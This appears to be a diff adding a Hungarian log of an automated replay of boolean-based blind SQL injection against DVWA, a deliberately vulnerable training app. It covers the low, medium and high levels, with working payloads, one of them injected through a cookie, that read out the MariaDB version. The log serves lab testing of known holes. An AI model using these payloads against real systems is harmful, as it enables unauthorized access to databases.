@@ -1,0 +1,13 @@
+2026-11-27T13:49:23Z === BLIND SQLi VISSZAJÁTSZÁS: LOW (2. kör) ===
+2026-11-27T13:49:23Z   restore OK (original-dvwa.sql) users	5 guestbook	1
+2026-11-27T13:49:30Z   -> low | SQL Injection (Blind): Boolean-alapú vak SQLi (GET)
+2026-11-27T13:49:33Z      [SIKER] 2.7 s, 8 kérés | 1' AND 1=1# -> exists; 1' AND 1=2# -> MISSING; 1' AND SUBSTRING(VERSION(),1,2)='11'# -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva
+2026-11-27T13:49:33Z === BLIND SQLi VISSZAJÁTSZÁS: MEDIUM (2. kör) ===
+2026-11-27T13:49:33Z   restore OK (original-dvwa.sql) users	5 guestbook	1
+2026-11-27T13:49:39Z   -> medium | SQL Injection (Blind): Boolean vak SQLi, numerikus, hex literál (POST lista)
+2026-11-27T13:49:43Z      [SIKER] 2.7 s, 6 kérés | 1 AND 1=1 -> exists; 1 AND 1=2 -> MISSING; 1 AND SUBSTRING(VERSION(),1,2)=0x3131 -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva
+2026-11-27T13:49:43Z === BLIND SQLi VISSZAJÁTSZÁS: HIGH (2. kör) ===
+2026-11-27T13:49:43Z   restore OK (original-dvwa.sql) users	5 guestbook	1
+2026-11-27T13:49:49Z   -> high | SQL Injection (Blind): Boolean vak SQLi a cookie-input.php által beállított 'id' sütiben
+2026-11-27T13:49:52Z      [SIKER] 2.9 s, 10 kérés | 1' AND 1=1# -> exists; 1' AND 1=2# -> MISSING; 1' AND SUBSTRING(VERSION(),1,2)='11'# -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva
+2026-11-27T13:49:53Z BLIND SQLi VISSZAJÁTSZÁS KÉSZ
